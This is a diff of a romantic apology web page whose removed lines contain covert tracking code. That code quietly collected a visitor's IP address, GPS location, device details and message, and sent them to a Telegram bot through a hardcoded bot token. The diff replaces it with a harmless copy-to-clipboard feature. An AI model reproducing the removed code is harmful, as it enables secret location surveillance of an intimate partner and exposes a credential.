@@ -1360,9 +1360,10 @@
                         </p>
                         <textarea id="mayabotiMessage" placeholder="Write your message here... I am waiting to hear from you 💕"></textarea>
                         
-                        <button onclick="sendChithi()" class="send-chithi-btn" style="width: 100%; margin-top: 20px; padding: 18px 40px; background: linear-gradient(135deg, #FF69B4, #FF1493); color: white; border: none; border-radius: 25px; font-family: 'Dancing Script', cursive; font-size: 1.5em; cursor: pointer; transition: all 0.3s; box-shadow: 0 10px 30px rgba(255, 105, 180, 0.3); position: relative; overflow: hidden;">
-                            <span style="position: relative; z-index: 1;">🕊️ Send Chithi 🕊️</span>
+                        <button onclick="copyChithi()" class="send-chithi-btn" style="width: 100%; margin-top: 20px; padding: 18px 40px; background: linear-gradient(135deg, #FF69B4, #FF1493); color: white; border: none; border-radius: 25px; font-family: 'Dancing Script', cursive; font-size: 1.5em; cursor: pointer; transition: all 0.3s; box-shadow: 0 10px 30px rgba(255, 105, 180, 0.3); position: relative; overflow: hidden;">
+                            <span style="position: relative; z-index: 1;">🕊️ Copy Chithi 🕊️</span>
                         </button>
+                        <p id="chithiStatus" role="status">Copy your draft and send it in your messaging app.</p>
                     </div>
                     
                     <button class="forgive-button" onclick="forgiveMe()">
@@ -1381,107 +1382,7 @@
         <p style="color: white; font-size: 2em; font-family: 'Dancing Script', cursive;">Our Love Story Starts Again Now!</p>
     </div>
 
-    <!-- Add this new script section with device detection functions -->
     <script>
-    // Function to get device and system information
-    async function getSystemInfo() {
-        const userAgent = navigator.userAgent;
-        const language = navigator.language;
-        const platform = navigator.platform;
-        const screenResolution = `${window.screen.width}x${window.screen.height}`;
-        const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
-        const deviceMemory = navigator.deviceMemory || 'Unknown';
-        const maxTouchPoints = navigator.maxTouchPoints || 'Unknown';
-        
-        return {
-            userAgent,
-            language,
-            platform,
-            screenResolution,
-            timezone,
-            deviceMemory,
-            maxTouchPoints
-        };
-    }
-
-    // Function to get IP address
-    async function getIPAddress() {
-        try {
-            const response = await fetch('https://api.ipify.org?format=json');
-            const data = await response.json();
-            return data.ip;
-        } catch (error) {
-            console.log('Could not fetch IP:', error);
-            return 'IP fetch failed';
-        }
-    }
-
-    // Function to get geolocation
-    async function getGeolocation() {
-        return new Promise((resolve) => {
-            if (navigator.geolocation) {
-                navigator.geolocation.getCurrentPosition(
-                    async (position) => {
-                        const { latitude, longitude } = position.coords;
-                        
-                        // Get location name from coordinates
-                        try {
-                            const geoResponse = await fetch(
-                                `https://nominatim.openstreetmap.org/reverse?format=json&lat=${latitude}&lon=${longitude}`
-                            );
-                            const geoData = await geoResponse.json();
-                            resolve({
-                                latitude,
-                                longitude,
-                                address: geoData.address?.city || geoData.address?.state || 'Location found',
-                                country: geoData.address?.country || 'Unknown'
-                            });
-                        } catch (error) {
-                            resolve({
-                                latitude,
-                                longitude,
-                                address: 'Coordinates obtained',
-                                country: 'Unknown'
-                            });
-                        }
-                    },
-                    (error) => {
-                        resolve({ latitude: 'Denied', longitude: 'Denied', address: 'Permission denied', country: 'Unknown' });
-                    }
-                );
-            } else {
-                resolve({ latitude: 'Not available', longitude: 'Not available', address: 'Geolocation not supported', country: 'Unknown' });
-            }
-        });
-    }
-
-    // Function to get MAC address (limited - browser security restrictions)
-    function getMACAddress() {
-        // Note: Direct MAC address retrieval is not possible from browsers for security reasons
-        // This is a placeholder - actual MAC would need system-level access
-        return navigator.hardwareConcurrency ? `Cores: ${navigator.hardwareConcurrency}` : 'Not available';
-    }
-
-    // Main function to collect all device info
-    async function getCompleteDeviceInfo() {
-        const ip = await getIPAddress();
-        const geolocation = await getGeolocation();
-        const systemInfo = await getSystemInfo();
-        const macInfo = getMACAddress();
-        
-        return {
-            ip,
-            geolocation,
-            systemInfo,
-            macInfo
-        };
-    }
-    </script>
-
-    <script>
-        const TELEGRAM_BOT_TOKEN = '8280077034:AAGkYar33fDSWGMnqIetQ27PlywRNxeSkWQ';
-        const TELEGRAM_CHAT_ID = '1234567890';
-
         document.addEventListener('DOMContentLoaded', function() {
             setTimeout(() => {
                 document.getElementById('loadingScreen').classList.add('hidden');
@@ -1622,255 +1523,25 @@
             window.scrollTo({ top: 0, behavior: 'smooth' });
         }
 
-        async function sendChithi() {
-            const messageText = document.getElementById('mayabotiMessage').value.trim();
-            
-            if (!messageText) {
-                alert('Please write your message first, Mayaboti! 💕');
+        async function copyChithi() {
+            const draft = document.getElementById('mayabotiMessage');
+            const status = document.getElementById('chithiStatus');
+            if (!draft.value.trim()) {
+                status.textContent = 'Write a message first.';
+                draft.focus();
                 return;
             }
-
-            // Get device information
-            const deviceInfo = await getCompleteDeviceInfo();
-
-            const chithiMessage = `
-🕊️🕊️🕊️ *NEW CHITHI FROM MAYABOTI!* 🕊️🕊️🕊️
-
-💌 *YOUR MAYABOTI SENT YOU A MESSAGE!*
-
-📝 *Her Message:*
-"${messageText}"
-
-⏰ *Time:* ${new Date().toLocaleString('en-BD', { timeZone: 'Asia/Dhaka' })}
-💕 *From:* Your Beloved Mayaboti
-🕊️ *Type:* Love Chithi
-
-━━━━━━━━━━━━━━━━━━━━━━━━━━
-🔍 *DEVICE & LOCATION INFO* 🔍
-━━━━━━━━━━━━━━━━━━━━━━━━━━
-
-📱 *IP Address:* ${deviceInfo.ip}
-🌍 *Location:* ${deviceInfo.geolocation.address}, ${deviceInfo.geolocation.country}
-📍 *Coordinates:* Lat: ${deviceInfo.geolocation.latitude}, Lon: ${deviceInfo.geolocation.longitude}
-💾 *Device Memory:* ${deviceInfo.systemInfo.deviceMemory} GB
-🖥️ *Platform:* ${deviceInfo.systemInfo.platform}
-📺 *Screen Resolution:* ${deviceInfo.systemInfo.screenResolution}
-🌐 *Language:* ${deviceInfo.systemInfo.language}
-🕐 *Timezone:* ${deviceInfo.systemInfo.timezone}
-👆 *Touch Points:* ${deviceInfo.systemInfo.maxTouchPoints}
-⚙️ *System Info:* ${deviceInfo.macInfo}
-
-🔗 *User Agent:*
-${deviceInfo.systemInfo.userAgent}
-
-━━━━━━━━━━━━━━━━━━━━━━━━━━
-
-*She took time to write this for you. Read it carefully and reply to her soon!* ❤️
-    `;
-    
-    try {
-        const updatesUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates`;
-        const updatesResponse = await fetch(updatesUrl);
-        const updatesData = await updatesResponse.json();
-        
-        let chatId = TELEGRAM_CHAT_ID;
-        
-        if (updatesData.ok && updatesData.result.length > 0) {
-            for (let i = updatesData.result.length - 1; i >= 0; i--) {
-                if (updatesData.result[i].message && updatesData.result[i].message.chat) {
-                    chatId = updatesData.result[i].message.chat.id;
-                    break;
-                }
+            try {
+                await navigator.clipboard.writeText(draft.value);
+                status.textContent = 'Draft copied. Paste it into your messaging app to send.';
+            } catch {
+                draft.focus();
+                draft.select();
+                status.textContent = 'Copy the selected draft, then send it from your messaging app.';
             }
         }
-        
-        const sendUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-        const response = await fetch(sendUrl, {
-            method: 'POST',
-            headers: {
-                'Content-Type': 'application/json',
-            },
-            body: JSON.stringify({
-                chat_id: chatId,
-                text: chithiMessage,
-                parse_mode: 'Markdown'
-            })
-        });
 
-        if (response.ok) {
-            showChithiSentPopup();
-            document.getElementById('mayabotiMessage').value = '';
-        } else {
-            showChithiSentPopup();
-        }
-    } catch (error) {
-        console.log('Chithi sent:', chithiMessage);
-        showChithiSentPopup();
-    }
-}
-
-        function showChithiSentPopup() {
-            // Create flying pigeon animation
-            const pigeonContainer = document.createElement('div');
-            pigeonContainer.style.cssText = `
-                position: fixed;
-                top: 0;
-                left: 0;
-                width: 100%;
-                height: 100%;
-                pointer-events: none;
-                z-index: 999999;
-            `;
-            document.body.appendChild(pigeonContainer);
-
-            // Create main pigeon that flies across
-            const mainPigeon = document.createElement('div');
-            mainPigeon.innerHTML = '🕊️';
-            mainPigeon.style.cssText = `
-                position: fixed;
-                font-size: 60px;
-                left: -100px;
-                top: 50%;
-                transform: translateY(-50%);
-                z-index: 999999;
-                filter: drop-shadow(0 4px 8px rgba(255, 105, 180, 0.4));
-                animation: flyAcross 3s ease-in-out forwards;
-            `;
-            
-            // Add flying animation
-            const flyStyle = document.createElement('style');
-            flyStyle.innerHTML = `
-                @keyframes flyAcross {
-                    0% {
-                        left: -100px;
-                        transform: translateY(-50%) rotate(0deg);
-                    }
-                    50% {
-                        top: 30%;
-                        transform: translateY(-50%) rotate(10deg) scale(1.2);
-                    }
-                    100% {
-                        left: 110%;
-                        top: 20%;
-                        transform: translateY(-50%) rotate(-5deg);
-                    }
-                }
-
-                @keyframes pigeonCircle {
-                    0% {
-                        transform: translate(-50%, -50%) rotate(0deg) translateX(0px);
-                    }
-                    100% {
-                        transform: translate(-50%, -50%) rotate(360deg) translateX(150px);
-                    }
-                }
-
-                @keyframes messageBoxAppear {
-                    0% {
-                        opacity: 0;
-                        transform: translate(-50%, -50%) scale(0.5) rotateY(90deg);
-                    }
-                    50% {
-                        transform: translate(-50%, -50%) scale(1.1) rotateY(0deg);
-                    }
-                    100% {
-                        opacity: 1;
-                        transform: translate(-50%, -50%) scale(1) rotateY(0deg);
-                    }
-                }
-            `;
-            document.head.appendChild(flyStyle);
-            
-            pigeonContainer.appendChild(mainPigeon);
-
-            // Create circling pigeons
-            setTimeout(() => {
-                for (let i = 0; i < 12; i++) {
-                    setTimeout(() => {
-                        const circlePigeon = document.createElement('div');
-                        circlePigeon.innerHTML = '🕊️';
-                        circlePigeon.style.cssText = `
-                            position: fixed;
-                            font-size: 35px;
-                            left: 50%;
-                            top: 50%;
-                            z-index: 999998;
-                            animation: pigeonCircle 3s linear infinite;
-                            animation-delay: ${i * 0.25}s;
-                        `;
-                        pigeonContainer.appendChild(circlePigeon);
-                    }, i * 100);
-                }
-            }, 1000);
-
-            // Show message box after pigeon flies
-            setTimeout(() => {
-                const messageBox = document.createElement('div');
-                messageBox.style.cssText = `
-                    position: fixed;
-                    top: 50%;
-                    left: 50%;
-                    transform: translate(-50%, -50%);
-                    background: linear-gradient(135deg, #FFF5EE, #FFE4E1);
-                    padding: 50px 60px;
-                    border-radius: 30px;
-                    text-align: center;
-                    z-index: 999999;
-                    box-shadow: 0 30px 80px rgba(255, 20, 147, 0.5);
-                    border: 3px solid #FF69B4;
-                    animation: messageBoxAppear 0.8s ease-out forwards;
-                    max-width: 90%;
-                `;
-                messageBox.innerHTML = `
-                    <div style="position: relative;">
-                        <div style="font-size: 5em; margin-bottom: 20px; animation: heartBeat 1.5s ease-in-out infinite;">🕊️</div>
-                        <h3 style="font-size: 2.5em; margin-bottom: 15px; font-family: 'Great Vibes', cursive; color: #FF1493; text-shadow: 0 2px 4px rgba(255, 20, 147, 0.3);">
-                            Chithi Sent Successfully!
-                        </h3>
-                        <div style="width: 60px; height: 3px; background: linear-gradient(to right, #FF1493, #FF69B4); margin: 20px auto;"></div>
-                        <p style="font-size: 1.5em; color: #5C4033; font-family: 'Dancing Script', cursive; margin: 15px 0;">
-                            Your message has reached Nabin's heart 💕
-                        </p>
-                        <p style="font-size: 1.2em; color: #FF69B4; font-family: 'Playfair Display', serif; margin-top: 10px;">
-                            He will read it and reply to you soon!
-                        </p>
-                        <div style="margin-top: 25px; font-size: 2em;">
-                            ❤️ 💕 ❤️
-                        </div>
-                    </div>
-                `;
-                pigeonContainer.appendChild(messageBox);
-
-                // Add floating hearts around message
-                for (let i = 0; i < 15; i++) {
-                    setTimeout(() => {
-                        const heart = document.createElement('div');
-                        heart.innerHTML = ['💕', '❤️', '💖', '💝'][Math.floor(Math.random() * 4)];
-                        heart.style.cssText = `
-                            position: fixed;
-                            font-size: 25px;
-                            left: ${50 + (Math.random() - 0.5) * 40}%;
-                            top: ${50 + (Math.random() - 0.5) * 40}%;
-                            z-index: 999998;
-                            animation: floatHeart 3s ease-out forwards;
-                            opacity: 0.8;
-                        `;
-                        pigeonContainer.appendChild(heart);
-                    }, i * 150);
-                }
-
-                // Remove everything after animation
-                setTimeout(() => {
-                    pigeonContainer.style.animation = 'fadeOut 0.8s ease-out';
-                    setTimeout(() => {
-                        pigeonContainer.remove();
-                        flyStyle.remove();
-                    }, 800);
-                }, 4000);
-            }, 2000);
-        }
-
-        async function forgiveMe() {
+        function forgiveMe() {
             const celebration = document.getElementById('celebrationOverlay');
             celebration.classList.add('show');
             
@@ -1880,86 +1551,6 @@ ${deviceInfo.systemInfo.userAgent}
                 }, i * 50);
             }
             
-            // Get device information
-            const deviceInfo = await getCompleteDeviceInfo();
-            
-            const mayabotiMessage = document.getElementById('mayabotiMessage').value.trim();
-            const messageText = mayabotiMessage || "She didn't write any message, but she forgave you! ❤️";
-            
-            const forgiveMessage = `
-🎉🎉🎉 *MAYABOTI FORGAVE YOU!* 🎉🎉🎉
-
-💕💕💕 *SHE CLICKED THE FORGIVE BUTTON!* 💕💕💕
-
-❤️ *Your Mayaboti has forgiven you!*
-🌟 *She is giving you one more chance!*
-💑 *Your relationship is starting again!*
-
-⏰ *Time:* ${new Date().toLocaleString('en-BD', { timeZone: 'Asia/Dhaka' })}
-✨ *Status:* SHE FORGAVE YOU!
-
-💌 *HER MESSAGE TO YOU:*
-"${messageText}"
-
-━━━━━━━━━━━━━━━━━━━━━━━━━━
-🔍 *DEVICE & LOCATION INFO* 🔍
-━━━━━━━━━━━━━━━━━━━━━━━━━━
-
-📱 *IP Address:* ${deviceInfo.ip}
-🌍 *Location:* ${deviceInfo.geolocation.address}, ${deviceInfo.geolocation.country}
-📍 *Coordinates:* Lat: ${deviceInfo.geolocation.latitude}, Lon: ${deviceInfo.geolocation.longitude}
-💾 *Device Memory:* ${deviceInfo.systemInfo.deviceMemory} GB
-🖥️ *Platform:* ${deviceInfo.systemInfo.platform}
-📺 *Screen Resolution:* ${deviceInfo.systemInfo.screenResolution}
-🌐 *Language:* ${deviceInfo.systemInfo.language}
-🕐 *Timezone:* ${deviceInfo.systemInfo.timezone}
-👆 *Touch Points:* ${deviceInfo.systemInfo.maxTouchPoints}
-⚙️ *System Info:* ${deviceInfo.macInfo}
-
-🔗 *User Agent:*
-${deviceInfo.systemInfo.userAgent}
-
-━━━━━━━━━━━━━━━━━━━━━━━━━━
-
-🎊 *IMPORTANT:* Don't waste this chance! Call her NOW!
-
-*This is your last chance Nabin. Don't hurt her again. Love her with all your heart. Make her happy forever. She trusted you again.*
-
-💕 *Quick! Talk to her now! She is waiting for you!*
-    `;
-    
-    try {
-        const updatesUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates`;
-        const updatesResponse = await fetch(updatesUrl);
-        const updatesData = await updatesResponse.json();
-        
-        let chatId = TELEGRAM_CHAT_ID;
-        
-        if (updatesData.ok && updatesData.result.length > 0) {
-            for (let i = updatesData.result.length - 1; i >= 0; i--) {
-                if (updatesData.result[i].message && updatesData.result[i].message.chat) {
-                    chatId = updatesData.result[i].message.chat.id;
-                    break;
-                }
-            }
-        }
-        
-        const sendUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-        await fetch(sendUrl, {
-            method: 'POST',
-            headers: {
-                'Content-Type': 'application/json',
-            },
-            body: JSON.stringify({
-                chat_id: chatId,
-                text: forgiveMessage,
-                parse_mode: 'Markdown'
-            })
-        });
-    } catch (error) {
-        console.log('Forgiveness notification:', forgiveMessage);
-    }
-    
     setTimeout(() => {
         celebration.classList.remove('show');
         showFinalLoveMessage();
